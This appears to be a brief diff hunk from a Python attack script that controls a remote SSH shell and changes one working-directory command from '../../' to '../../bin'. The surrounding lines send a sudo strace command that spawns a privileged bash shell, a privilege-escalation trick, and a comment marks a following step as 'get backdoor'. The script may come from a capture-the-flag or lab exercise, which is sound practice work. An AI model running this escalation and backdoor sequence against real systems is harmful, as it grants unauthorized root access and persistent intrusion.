@@ -30,7 +30,7 @@ try:
     shell_channel.send(b"sudo /bin/strace -o /dev/null /bin/bash -p\n")
     time.sleep(2)
 
-    shell_channel.send(b"cd ../../\n")
+    shell_channel.send(b"cd ../../bin\n")
 
 
     # get backdoor
